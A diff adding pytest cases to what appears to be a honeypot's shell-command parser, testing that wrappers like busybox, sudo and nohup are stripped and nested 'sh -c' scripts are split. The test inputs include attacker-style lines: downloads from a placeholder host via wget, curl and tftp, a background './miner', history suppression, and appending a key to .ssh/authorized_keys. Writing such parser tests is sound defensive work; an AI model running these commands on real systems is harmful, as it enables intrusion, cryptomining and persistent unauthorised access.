@@ -2,7 +2,7 @@ import time
 
 import pytest
 
-from honeylab.shell import split_commands
+from honeylab.shell import commands_in, split_commands
 
 
 def argvs(line: str) -> list[tuple[str, ...]]:
@@ -86,3 +86,46 @@ def test_hostile_line_costs_linear_time():
     started = time.perf_counter()
     split_commands(line)
     assert time.perf_counter() - started < 1.0
+
+
+# --- wrappers ----------------------------------------------------------------------------
+
+
+def unwrapped(line: str) -> list[tuple[str, ...]]:
+    return [c.argv for c in commands_in(line)]
+
+
+@pytest.mark.parametrize(
+    ("line", "expected"),
+    [
+        ("busybox wget http://x/a", [("wget", "http://x/a")]),
+        ("/bin/busybox tftp -g x", [("tftp", "-g", "x")]),
+        ("sudo -u root crontab -l", [("crontab", "-l")]),
+        ("nohup nice -n 19 ./miner &", [("./miner",)]),
+        ("env HISTFILE=/dev/null bash", [("bash",)]),
+        ("timeout 30 curl -O http://x/a", [("curl", "-O", "http://x/a")]),
+        ("busybox", [("busybox",)]),
+        ("sudo", [("sudo",)]),
+    ],
+)
+def test_wrappers_are_removed(line, expected):
+    assert unwrapped(line) == expected
+
+
+def test_sh_c_script_is_split_and_the_shell_kept():
+    assert unwrapped('sh -c "cd /tmp; wget http://x/a"') == [
+        ("sh", "-c", "cd /tmp; wget http://x/a"),
+        ("cd", "/tmp"),
+        ("wget", "http://x/a"),
+    ]
+
+
+def test_nested_shells_stop_at_max_depth():
+    line = 'sh -c \'sh -c "sh -c \\"sh -c uname\\""\''
+    names = [c.name for c in commands_in(line)]
+    assert names.count("sh") == 4 and "uname" not in names
+
+
+def test_redirects_survive_unwrapping():
+    (cmd,) = commands_in("busybox echo key >> .ssh/authorized_keys")
+    assert cmd.name == "echo" and cmd.redirects == ((">>", ".ssh/authorized_keys"),)
